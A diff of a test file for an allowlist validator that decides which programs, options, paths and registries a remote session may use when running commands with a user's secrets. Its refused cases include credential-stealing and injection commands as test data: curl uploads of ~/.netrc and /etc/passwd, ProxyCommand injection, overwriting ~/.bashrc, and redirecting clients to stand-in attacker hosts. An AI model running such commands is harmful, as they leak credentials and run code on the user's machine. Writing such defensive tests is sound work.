@@ -2,8 +2,10 @@
  * A session on another machine asks only for a program on the list,
  * named bare, and only for what the list lets by of it: nothing that
  * hands a credential of Joel's back, changes how a program is set up
- * at home or runs a program the command doesn't show, and no word
- * naming a path outside the ask's own folder.
+ * at home or runs a program the command doesn't show, no option but
+ * those listed for it, no address but an http or https one of a host
+ * that is none of home's, and no word naming a path outside the ask's
+ * own folder.
  */
 
 import { describe, expect, it } from "vitest";
@@ -12,47 +14,48 @@ import { notAsked } from "../../../../lib/internal/secrets/room-ask-programs.ts"
 const HANDS_BACK = "would hand a credential of Joel's back to the room";
 const SETS_UP = "would change how the program is set up at home";
 const RUNS = "would run a program at home that the command doesn't show";
-const SENDS =
-	"would send what the program keeps of Joel's to a place the room names";
 const APART =
 	"a word after an option is read both as its value and as the program's next word, so a value is written against its option (--namespace=x)";
+const LISTED =
+	"curl, wget, xh, http, https, gh, gcloud, gsutil, bq, kubectl, helm, crane, skopeo, docker, podman, nerdctl, buildah";
 
 describe("a program a room asks to run with a secret", () => {
 	it.each([
 		[["curl", "-H", "Authorization: Bearer $TOKEN", "https://example.com/v1"]],
-		[["wget", "-O", "-", "https://example.com/list"]],
-		[["xh", "get", "https://example.com/list"]],
-		[["http", "example.com/list"]],
+		[["curl", "-sSf", "https://example.com/v1"]],
+		[["wget", "--max-redirect=0", "-O", "-", "https://example.com/list"]],
+		[["xh", "--ignore-netrc", "get", "https://example.com/list"]],
+		[["http", "--ignore-netrc", "https://example.com/list"]],
+		[["https", "--ignore-netrc", "--print=b", "POST", "example.com/x", "a=b"]],
 		[["gh", "api", "repos/o/r/issues", "--jq", ".[].title"]],
+		[["gh", "api", "repos/o/r", "-f", "name=x", "-f", "title=y"]],
 		[["gh", "release", "upload", "v1", "dist.tgz", "-R", "o/r"]],
 		[["gh", "pr", "list", "-R", "o/r"]],
+		[["gh", "pr", "view", "1", "--json=title"]],
 		[["gh", "secret", "set", "NAME", "--body", "$SECRET", "-R", "o/r"]],
+		[["gh", "label", "create", "x", "-f", "-d", "what it is", "-c", "ff0000"]],
 		[["gcloud", "auth", "list"]],
+		[["gcloud", "beta", "auth", "list"]],
 		[["gcloud", "config", "list"]],
 		[["gcloud", "beta", "compute", "instances", "list", "--project=x"]],
+		[["gcloud", "compute", "instances", "list", "--quiet"]],
 		[["gcloud", "compute", "ssh", "vm", "--command=uptime"]],
-		[["gcloud", "--quiet", "compute", "instances", "list"]],
-		[["gcloud", "beta", "auth", "list"]],
-		[["kubectl", "apply", "--server-side", "--filename=https://x.example/y"]],
-		[["kubectl", "get", "pods", "--namespace=x", "--output=json"]],
-		[["kubectl", "logs", "-f", "pod"]],
-		[["helm", "list", "--kube-context=x"]],
-		[["gh", "pr", "view", "1", "--json=title"]],
-		[["gh", "api", "repos/o/r", "-f", "name=x", "-f", "title=y"]],
-		[["gsutil", "-m", "cp", "gs://a/x", "gs://b/x"]],
-		[["bq", "ls", "--format=json"]],
-		[["curl", "-sSfL", "https://example.com/v1"]],
-		[["http", "--print=b", "example.com/list"]],
 		// A word held back as a program's first is any word after it.
 		[["gcloud", "compute", "instances", "describe", "components"]],
 		[["gcloud", "config", "get", "set"]],
 		[["gsutil", "ls", "gs://bucket/x"]],
-		[["bq", "ls"]],
+		[["gsutil", "-m", "cp", "gs://a/x", "gs://b/x"]],
+		[["bq", "ls", "--format=json"]],
 		[["kubectl", "get", "pods", "-A"]],
-		[["kubectl", "config", "view"]],
+		[["kubectl", "get", "pods", "-ojson"]],
+		[["kubectl", "get", "pods", "--namespace=x", "--output=json"]],
+		[["kubectl", "config", "view", "--minify"]],
 		[["kubectl", "config", "current-context"]],
 		[["kubectl", "apply", "-f", "https://example.com/x.yaml"]],
+		[["kubectl", "apply", "--server-side", "--filename=https://x.example/y"]],
+		[["kubectl", "logs", "-f", "pod"]],
 		[["helm", "list", "-A"]],
+		[["helm", "list", "--kube-context=x"]],
 		[["helm", "repo", "list"]],
 		[["helm", "upgrade", "x", "oci://ghcr.io/o/chart", "--set=a=b"]],
 		[["docker", "pull", "ghcr.io/o/r:tag"]],
@@ -76,7 +79,7 @@ describe("a program a room asks to run with a secret", () => {
 		[["constructor", "x"], "constructor"],
 	])("is refused by name where %j runs one on no list", (call, program) => {
 		expect(notAsked(call)).toEqual({
-			why: `its command runs ${program}, which isn't among the programs a room may ask to run with a secret (curl, wget, xh, http, https, gh, gcloud, gsutil, bq, kubectl, helm, crane, skopeo, docker, podman, nerdctl, buildah); one is added by a line in lib/internal/secrets/room-ask-programs.ts`,
+			why: `its command runs ${program}, which isn't among the programs a room may ask to run with a secret (${LISTED}); one is added by a line in lib/internal/secrets/room-ask-programs.ts`,
 			unlisted: program,
 		});
 	});
@@ -108,7 +111,7 @@ describe("a program a room asks to run with a secret", () => {
 		const not = notAsked(call);
 
 		expect(not?.why).toBe(
-			`its command names its program by a path (${call[0]}), and a room may ask for one only by its name, one of curl, wget, xh, http, https, gh, gcloud, gsutil, bq, kubectl, helm, crane, skopeo, docker, podman, nerdctl, buildah`,
+			`its command names its program by a path (${call[0]}), and a room may ask for one only by its name, one of ${LISTED}`,
 		);
 		expect(not).not.toHaveProperty("unlisted");
 	});
@@ -136,6 +139,13 @@ describe("what a room asks of a listed program", () => {
 		[["podman", "logout"], "podman", "logout"],
 		[["nerdctl", "exec", "x", "id"], "nerdctl", "exec"],
 		[["buildah", "bud", "."], "buildah", "bud"],
+		// The round on #2758: gcloud's first words were open.
+		[["gcloud", "components", "install", "x"], "gcloud", "components"],
+		[["gcloud", "init"], "gcloud", "init"],
+		[["gcloud", "cloud-shell", "ssh"], "gcloud", "cloud-shell"],
+		[["gcloud", "emulators", "pubsub", "start"], "gcloud", "emulators"],
+		[["gcloud", "beta", "interactive"], "gcloud", "interactive"],
+		[["gcloud", "ai-platform", "local", "predict"], "gcloud", "ai-platform"],
 	])(
 		"is refused where %j has %s run %s, a first word not its own",
 		(call, program, verb) => {
@@ -211,34 +221,20 @@ describe("what a room asks of a listed program", () => {
 			SETS_UP,
 		],
 		[["gcloud", "compute", "config-ssh"], "gcloud run config-ssh", SETS_UP],
-		[
-			["gcloud", "container", "--project", "x", "clusters", "get-credentials"],
-			"gcloud run get-credentials",
-			SETS_UP,
-		],
-		[
-			["gh", "issue", "develop", "1", "--checkout"],
-			"gh issue run develop",
-			RUNS,
-		],
+		[["gcloud", "sql", "connect", "db"], "gcloud sql run connect", RUNS],
+		[["gh", "issue", "develop", "1"], "gh issue run develop", RUNS],
 		[
 			["kubectl", "apply", "edit-last-applied", "deploy/x"],
 			"kubectl run edit-last-applied",
 			RUNS,
 		],
-		[
-			["gcloud", "components", "install", "x"],
-			"gcloud run components",
-			SETS_UP,
-		],
-		[["gcloud", "init"], "gcloud run init", SETS_UP],
 		[["gsutil", "config"], "gsutil run config", SETS_UP],
 		[["bq", "init"], "bq run init", SETS_UP],
 		[["skopeo", "login", "ghcr.io"], "skopeo run login", SETS_UP],
 		[["skopeo", "logout", "ghcr.io"], "skopeo run logout", SETS_UP],
 		[["gh", "pr", "checkout", "1"], "gh pr run checkout", RUNS],
 		[["gh", "pr", "-R", "o/r", "checkout", "1"], "gh pr run checkout", RUNS],
-		[["gh", "pr", "create", "--fill"], "gh pr run create", RUNS],
+		[["gh", "pr", "create"], "gh pr run create", RUNS],
 		[["gh", "pr", "new"], "gh pr run new", RUNS],
 	])(
 		"is refused where %j has a verb the list holds back",
@@ -272,105 +268,6 @@ describe("what a room asks of a listed program", () => {
 	);
 
 	it.each([
-		[
-			["kubectl", "config", "view", "--raw"],
-			"kubectl config --raw",
-			HANDS_BACK,
-		],
-		[
-			["kubectl", "config", "view", "--minify", "--raw=true"],
-			"kubectl config --raw",
-			HANDS_BACK,
-		],
-		[
-			["helm", "template", "x", "--post-renderer=./x"],
-			"helm --post-renderer",
-			RUNS,
-		],
-		[
-			["helm", "install", "x", "y", "--post-renderer-args=a"],
-			"helm --post-renderer-args",
-			RUNS,
-		],
-		[
-			["gcloud", "compute", "ssh", "vm", "--ssh-flag=-oProxyCommand=x"],
-			"gcloud --ssh-flag",
-			RUNS,
-		],
-		[
-			["gcloud", "compute", "scp", "--scp-flag=-oProxyCommand=x", "a", "vm:b"],
-			"gcloud --scp-flag",
-			RUNS,
-		],
-		[
-			["gcloud", "cloud-shell", "ssh", "--ssh-flag=-oProxyCommand=x"],
-			"gcloud --ssh-flag",
-			RUNS,
-		],
-		[
-			["gcloud", "projects", "list", "--log-http"],
-			"gcloud --log-http",
-			HANDS_BACK,
-		],
-		// The round on #2758, B: each hands back, or sends away, what
-		// the program keeps of Joel's.
-		[
-			["kubectl", "config", "view", "--flatten"],
-			"kubectl config --flatten",
-			HANDS_BACK,
-		],
-		[["bq", "--apilog=-", "ls"], "bq --apilog", HANDS_BACK],
-		[["bq", "--api=https://x.example", "ls"], "bq --api", SENDS],
-		[
-			["docker", "--host=tcp://x.example:2375", "pull", "y"],
-			"docker --host",
-			SENDS,
-		],
-		[["podman", "--url=tcp://x.example", "pull", "y"], "podman --url", SENDS],
-		[
-			["kubectl", "get", "pods", "--server=https://x.example"],
-			"kubectl --server",
-			SENDS,
-		],
-		[
-			["helm", "list", "--kube-apiserver=https://x.example"],
-			"helm --kube-apiserver",
-			SENDS,
-		],
-		[
-			["curl", "--netrc", "-v", "https://example.com"],
-			"curl --netrc",
-			HANDS_BACK,
-		],
-		[
-			["curl", "--netrc-file=x", "https://example.com"],
-			"curl --netrc-file",
-			HANDS_BACK,
-		],
-		[["http", "--session=x", "example.com"], "http --session", HANDS_BACK],
-		[
-			["xh", "--session-read-only=x", "example.com"],
-			"xh --session-read-only",
-			HANDS_BACK,
-		],
-		[["gh", "pr", "view", "1", "--web"], "gh --web", RUNS],
-		[
-			["kubectl", "create", "--filename=x.yaml", "--edit"],
-			"kubectl --edit",
-			RUNS,
-		],
-		// A name cut short is the name, to a program that takes it so.
-		[["bq", "--apil=-", "ls"], "bq --apil", HANDS_BACK],
-	])(
-		"is refused where %j gives an option the list holds back",
-		(call, gives, why) => {
-			expect(notAsked(call)?.why).toBe(
-				`its command gives ${gives}, which ${why}`,
-			);
-		},
-	);
-
-	it.each([
 		[["gcloud", "compute", "ssh", "vm", "--", "-o", "ProxyCommand=x"]],
 		[
 			[
@@ -390,83 +287,20 @@ describe("what a room asks of a listed program", () => {
 		);
 	});
 
-	// The round on #2758, B: which letters after a dash a program takes
-	// for options is its own to say, so the letter is refused anywhere
-	// among them.
-	it.each([
-		[
-			["curl", "-n", "-v", "https://example.com"],
-			"curl",
-			"n",
-			"-n",
-			HANDS_BACK,
-		],
-		[["curl", "-svn", "https://example.com"], "curl", "n", "-svn", HANDS_BACK],
-		[["gsutil", "-D", "ls", "gs://b"], "gsutil", "D", "-D", HANDS_BACK],
-		[["gsutil", "-DD", "ls", "gs://b"], "gsutil", "D", "-DD", HANDS_BACK],
-		[
-			["gsutil", "-oCredentials:gs_host=x.example", "ls"],
-			"gsutil",
-			"o",
-			"-oCredentials:gs_host=x.example",
-			SENDS,
-		],
-		[
-			["docker", "-Htcp://x.example", "pull", "y"],
-			"docker",
-			"H",
-			"-Htcp://x.example",
-			SENDS,
-		],
-		[
-			["kubectl", "get", "pods", "-shttps://x.example"],
-			"kubectl",
-			"s",
-			"-shttps://x.example",
-			SENDS,
-		],
-		[["gh", "issue", "view", "1", "-w"], "gh", "w", "-w", RUNS],
-		// What it costs: a value written against its letter that holds one.
-		[["kubectl", "get", "pods", "-ojson"], "kubectl", "s", "-ojson", SENDS],
-	])(
-		"is refused where %j gives %s a word that may be read as -%s",
-		(call, program, letter, word, why) => {
-			expect(notAsked(call)?.why).toContain(
-				`its command gives ${program} a word that may be read as -${letter} (${word}), which ${why}; another option is written by its long name, or apart from its value`,
-			);
-		},
-	);
-
 	// HBZALA's finding on #2758, and the round's F7: an option written
 	// apart from its value moved the verb out from under its rule.
 	it.each([
 		[
 			["gcloud", "--project", "x", "auth", "print-access-token"],
-			"gcloud auth run print-access-token",
-		],
-		[
-			["gcloud", "--account", "x", "config", "config-helper", "--format=json"],
-			"gcloud config run config-helper",
+			"gcloud run x",
 		],
 		[
 			["gcloud", "config", "--project", "x", "config-helper"],
 			"gcloud config run config-helper",
 		],
 		[
-			["kubectl", "-n", "get", "config", "view", "--raw"],
-			"gives kubectl config --raw",
-		],
-		[
-			[
-				"kubectl",
-				"-n",
-				"get",
-				"config",
-				"set-credentials",
-				"u",
-				"--exec-command=x",
-			],
-			"kubectl config run set-credentials",
+			["kubectl", "-n", "get", "config", "set-context", "x"],
+			"kubectl config run set-context",
 		],
 		[["kubectl", "-n", "get", "proxy"], "kubectl run proxy"],
 		[
@@ -482,6 +316,12 @@ describe("what a room asks of a listed program", () => {
 			"gh run auth",
 		],
 		[["docker", "--context", "pull", "run", "alpine", "id"], "docker run run"],
+		// Read both ways whatever the option is listed as taking: a row
+		// that is wrong of an option moves no verb.
+		[
+			["kubectl", "-A", "get", "config", "set-context", "x"],
+			"kubectl config run set-context",
+		],
 	])(
 		"is refused where %j may be read as a call the list holds back",
 		(call, says) => {
@@ -493,12 +333,161 @@ describe("what a room asks of a listed program", () => {
 	);
 
 	it("is refused where more options stand apart from their values than are read", () => {
-		const apart = Array.from({ length: 80 }, () => ["-a", "v"]).flat();
+		const apart = Array.from({ length: 80 }, () => ["--quiet", "v"]).flat();
 
 		expect(notAsked(["gcloud", ...apart, "auth", "list"])?.why).toBe(
 			`its command writes more options apart from their values than are read; ${APART}`,
 		);
 	});
+});
+
+describe("an option a room writes for a listed program", () => {
+	// The round on #2758, B to D, and HBZALA's ruling on it: each was a
+	// row of its own, and any option no row named was let by.
+	it.each([
+		// A credential of Joel's shown.
+		[["curl", "--netrc", "-v", "https://example.com"], "--netrc"],
+		[["curl", "--netrc-file", "x", "https://example.com"], "--netrc-file"],
+		[["kubectl", "config", "view", "--raw"], "--raw"],
+		[["kubectl", "config", "view", "--minify", "--raw=true"], "--raw"],
+		[["kubectl", "config", "view", "--flatten"], "--flatten"],
+		[["bq", "--apilog=-", "ls"], "--apilog"],
+		[["gcloud", "projects", "list", "--log-http"], "--log-http"],
+		[["http", "--session=x", "example.com"], "--session"],
+		[["xh", "--session-read-only=x", "example.com"], "--session-read-only"],
+		// The server, daemon or proxy a program speaks to.
+		[["bq", "--api=https://x.example", "ls"], "--api"],
+		[["docker", "--host=tcp://x.example:2375", "pull", "y"], "--host"],
+		[["podman", "--url=tcp://x.example", "pull", "y"], "--url"],
+		[["kubectl", "get", "pods", "--server=https://x.example"], "--server"],
+		[
+			["helm", "list", "--kube-apiserver=https://x.example"],
+			"--kube-apiserver",
+		],
+		[
+			["curl", "--resolve", "example.com:443:127.0.0.1", "https://example.com"],
+			"--resolve",
+		],
+		[["curl", "--proxy", "http://x.example", "https://example.com"], "--proxy"],
+		[
+			["curl", "--unix-socket", "docker.sock", "https://x.example/"],
+			"--unix-socket",
+		],
+		[
+			["curl", "--abstract-unix-socket", "x", "https://x.example/"],
+			"--abstract-unix-socket",
+		],
+		[["curl", "--proto-redir", "all", "https://x.example/"], "--proto-redir"],
+		[
+			["curl", "--location-trusted", "https://x.example/"],
+			"--location-trusted",
+		],
+		[["curl", "--proto-default", "sftp", "x.example/y"], "--proto-default"],
+		// What stops a program checking who it speaks to.
+		[["curl", "--insecure", "https://example.com"], "--insecure"],
+		[
+			["wget", "--no-check-certificate", "https://example.com"],
+			"--no-check-certificate",
+		],
+		[
+			["kubectl", "get", "pods", "--insecure-skip-tls-verify"],
+			"--insecure-skip-tls-verify",
+		],
+		// A program run at home, or settings read from a file.
+		[["helm", "template", "x", "--post-renderer=./x"], "--post-renderer"],
+		[
+			["helm", "install", "x", "y", "--post-renderer-args=a"],
+			"--post-renderer-args",
+		],
+		[
+			["gcloud", "compute", "ssh", "vm", "--ssh-flag=-oProxyCommand=x"],
+			"--ssh-flag",
+		],
+		[
+			["gcloud", "compute", "scp", "--scp-flag=-oProxyCommand=x", "a", "vm:b"],
+			"--scp-flag",
+		],
+		[["gh", "pr", "view", "1", "--web"], "--web"],
+		[["kubectl", "create", "--filename=x.yaml", "--edit"], "--edit"],
+		[["kubectl", "get", "pods", "--kubeconfig=k.yaml"], "--kubeconfig"],
+		[["gcloud", "projects", "list", "--flags-file=f.yaml"], "--flags-file"],
+		// A name cut short is no name here, whatever the program takes it for.
+		[["bq", "--apil=-", "ls"], "--apil"],
+		[["wget", "--out=x", "https://example.com"], "--out"],
+		[["kubectl", "get", "pods", "--namesp=x"], "--namesp"],
+	])("is refused where %j writes one on no list", (call, option) => {
+		expect(notAsked(call)?.why).toBe(
+			`its command gives ${call[0]} ${option}, which isn't among the options a room may write for ${call[0]}; one is written by its whole name, a short one by its long name where it isn't listed, and one is added by a word in lib/internal/secrets/room-ask-options.ts`,
+		);
+	});
+
+	it.each([
+		[["curl", "-n", "-v", "https://example.com"], "-n", ""],
+		[["curl", "-svn", "https://example.com"], "-n", " (in -svn)"],
+		[["curl", "-skL", "https://example.com"], "-k", " (in -skL)"],
+		[["curl", "-x", "http://x.example", "https://example.com"], "-x", ""],
+		[["gsutil", "-D", "ls", "gs://b"], "-D", ""],
+		[["gsutil", "-mD", "ls", "gs://b"], "-D", " (in -mD)"],
+		[
+			["gsutil", "-oCredentials:gs_host=x.example", "ls"],
+			"-o",
+			" (in -oCredentials:gs_host=x.example)",
+		],
+		[
+			["docker", "-Htcp://x.example", "pull", "y"],
+			"-H",
+			" (in -Htcp://x.example)",
+		],
+		[
+			["kubectl", "get", "pods", "-shttps://x.example"],
+			"-s",
+			" (in -shttps://x.example)",
+		],
+		[["gh", "issue", "view", "1", "-w"], "-w", ""],
+		// One that a command takes with a value and another with none.
+		[["kubectl", "top", "pods", "-f", "x"], "-f", ""],
+		[["gh", "pr", "merge", "1", "-d"], "-d", ""],
+	])(
+		"is refused where %j writes a short one on no list",
+		(call, option, within) => {
+			expect(notAsked(call)?.why).toContain(
+				`its command gives ${call[0]} ${option}${within}, which isn't among the options a room may write for ${call[0]}; `,
+			);
+		},
+	);
+
+	it.each([
+		[["kubectl", "get", "pods", "-n"], "-n"],
+		[["kubectl", "get", "pods", "--namespace"], "--namespace"],
+		[["curl", "https://example.com", "-H"], "-H"],
+	])("is refused where %j gives one no value", (call, option) => {
+		expect(notAsked(call)?.why).toBe(
+			`its command gives ${call[0]} ${option} with no value after it`,
+		);
+	});
+
+	it("is refused where curl is given a value after =, which it takes only as the next word", () => {
+		expect(notAsked(["curl", "--output=x", "https://example.com"])?.why).toBe(
+			"its command gives curl --output=x, and curl takes an option's value only as its next word",
+		);
+	});
+
+	it.each([
+		[["kubectl", "logs", "-f", "pod", "-p"]],
+		[["kubectl", "patch", "deploy/x", "-p", '{"a":1}', "-f", "x.yaml"]],
+		[["kubectl", "get", "-f", "x.yaml", "-o", "yaml"]],
+		[["curl", "-XPOST", "-d", "-x", "https://example.com"]],
+		[["helm", "upgrade", "-i", "x", "y", "-f", "values.yaml", "-n", "ns"]],
+		[["kubectl", "exec", "pod", "--", "curl", "--insecure", "https://x/"]],
+		[["gh", "api", "repos/o/r", "-X", "POST", "-H", "Accept: x", "-F", "n=1"]],
+		[["kubectl", "delete", "pod", "x", "--force", "--grace-period=0"]],
+		[["kubectl", "get", "pods", "--all-namespaces=true"]],
+	])(
+		"is let by where %j writes those listed, as its command takes them",
+		(call) => {
+			expect(notAsked(call)).toBeUndefined();
+		},
+	);
 });
 
 describe("a path a room's command names", () => {
@@ -524,19 +513,13 @@ describe("a path a room's command names", () => {
 		[["wget", "-4O../x", "https://example.com"], "-4O../x"],
 		[["curl", "-o", "~/.bashrc", "https://example.com"], "~/.bashrc"],
 		[
-			["curl", "--output=~joel/.bashrc", "https://example.com"],
-			"--output=~joel/.bashrc",
+			["wget", "--output-document=~joel/.bashrc", "https://example.com"],
+			"--output-document=~joel/.bashrc",
 		],
 		[["wget", "-P", "~", "https://example.com"], "~"],
 		[["curl", "-o", "../x", "https://example.com"], "../x"],
 		[["curl", "-o", "a/../../x", "https://example.com"], "a/../../x"],
-		[["curl", "-o..", "https://example.com"], "-o.."],
-		[
-			["curl", "--unix-socket", "/var/run/docker.sock", "http://x/"],
-			"/var/run/docker.sock",
-		],
-		[["curl", "-o", "/dev/null/x", "https://example.com"], "/dev/null/x"],
-		[["curl", "-o", "/dev/nullx", "https://example.com"], "/dev/nullx"],
+		[["curl", "-o", "..", "https://example.com"], ".."],
 		[["gh", "api", "/repos/o/r"], "/repos/o/r"],
 		[
 			["gh", "api", "repos/o/r", "-F", "body=@/etc/passwd"],
@@ -566,14 +549,86 @@ describe("a path a room's command names", () => {
 		},
 	);
 
+	// The round on #2758, A: a path past the patterns, in the ways an
+	// option of the program's own names a file.
+	it.each([
+		[["curl", "-F", "x=</home/joel/.netrc", "https://example.com"], "-F"],
+		[["curl", "-F", 'x=@"/etc/passwd"', "https://example.com"], "-F"],
+		[["curl", "--form", 'x=@a;filename="/b"', "https://example.com"], "--form"],
+		[["curl", "-T", "{/etc/hostname,x}", "https://example.com"], "-T"],
+		[["curl", "-T", "{x,../y}", "https://example.com"], "-T"],
+		[
+			["curl", "-w", "%output{/home/joel/.bashrc}", "https://example.com"],
+			"-w",
+		],
+		[
+			["curl", "-w", "%output{>>~/.bashrc}%{json}", "https://example.com"],
+			"-w",
+		],
+		[
+			["curl", "--write-out", "%{stderr}%output{>../x}", "https://example.com"],
+			"--write-out",
+		],
+		[
+			["helm", "install", "x", "y", "--values", "a.yaml,/home/joel/b"],
+			"--values",
+		],
+		[["helm", "install", "x", "y", "-f", "a.yaml,~/b.yaml"], "-f"],
+	])("is refused where %j names one as its option does", (call, option) => {
+		const why = notAsked(call)?.why;
+
+		expect(why).toContain(
+			`its command names a path outside its own folder (${option} `,
+		);
+		expect(why).toContain("), and a room has no files at home");
+	});
+
+	// The same round: an image tool's folders and files, written with
+	// more slashes than one.
+	it.each([
+		[
+			["skopeo", "copy", "dir://home/joel/x", "docker://r/x"],
+			"dir://home/joel/x",
+		],
+		[["skopeo", "copy", "docker://r/x", "oci:x:tag"], "oci:x:tag"],
+		[["podman", "push", "x", "oci-archive:x.tar"], "oci-archive:x.tar"],
+		[["podman", "pull", "docker-archive://x.tar"], "docker-archive://x.tar"],
+		[["buildah", "push", "x", "DIR:x"], "DIR:x"],
+		[["skopeo", "inspect", "containers-storage:x"], "containers-storage:x"],
+		[["podman", "pull", "docker-daemon:x:latest"], "docker-daemon:x:latest"],
+	])("is refused where %j takes an image from no registry", (call, word) => {
+		expect(notAsked(call)?.why).toBe(
+			`its command has ${call[0]} take an image from somewhere other than a registry (${word}), and a room has no files at home`,
+		);
+	});
+
+	// A registry is reached too.
+	it.each([
+		[["docker", "pull", "localhost:5000/x:1"], "localhost:5000"],
+		[["docker", "push", "LOCALHOST/x"], "LOCALHOST"],
+		[["podman", "pull", "10.0.0.5:5000/x"], "10.0.0.5:5000"],
+		[["nerdctl", "tag", "a:1", "optimus.local/a:1"], "optimus.local"],
+		[["crane", "manifest", "127.0.0.1:8080/a/b"], "127.0.0.1:8080"],
+		[["skopeo", "inspect", "docker://localhost:5000/x"], "localhost:5000"],
+		[["helm", "pull", "oci://localhost:5000/charts/x"], "localhost:5000"],
+		[
+			["helm", "install", "x", "oci://registry.internal/c"],
+			"registry.internal",
+		],
+	])("is refused where %j reaches a registry at home", (call, registry) => {
+		expect(notAsked(call)?.why).toBe(
+			`its command has ${call[0]} reach the registry ${registry}, and a room's ask reaches only a host named with a dot, none of them at home`,
+		);
+	});
+
 	it.each([
 		[["curl", "-o", "/dev/null", "https://example.com"]],
 		[
 			[
-				"curl",
-				"--output=/dev/null",
-				"-d",
-				"@/dev/stdin",
+				"wget",
+				"--max-redirect=0",
+				"--output-document=/dev/null",
+				"--post-file=/dev/stdin",
 				"https://example.com",
 			],
 		],
@@ -583,9 +638,24 @@ describe("a path a room's command names", () => {
 		[["curl", "-d", "@body.json", "https://user@example.com:8443/x"]],
 		[["curl", "-H", "Accept: */*", "https://example.com"]],
 		[["curl", 'https://example.com/q?query=up{job=~"x"}']],
+		[["curl", "-d", '{"path":"/v1/x"}', "https://example.com"]],
+		[["curl", "-F", "x=@a.txt;type=text/plain", "https://example.com"]],
+		[["curl", "-T", "{a,b}.txt", "https://example.com/up/"]],
+		[
+			[
+				"curl",
+				"-w",
+				"%{http_code} %{json}\n%output{out.txt}",
+				"https://example.com",
+			],
+		],
+		[["helm", "install", "x", "y", "-f", "a.yaml,b.yaml", "--set", "p=x/y"]],
 		[["gh", "issue", "create", "--title", "the profile: x", "-R", "o/r"]],
 		[["gh", "api", "repos/o/r", "--jq", ".[] | select(.a == 1) | .b"]],
 		[["docker", "pull", "ghcr.io/o/r:1.2"]],
+		[["docker", "pull", "library/ubuntu:22.04"]],
+		[["crane", "push", "./dist/x.tar", "ghcr.io/o/r:1"]],
+		[["helm", "install", "x", "charts.d/y"]],
 		[["kubectl", "get", "pods", "-o", "jsonpath={.items[0].metadata.name}"]],
 		[["gsutil", "cp", "x.tgz", "gs://bucket/dir/x.tgz"]],
 	])("is let by where %j names none", (call) => {
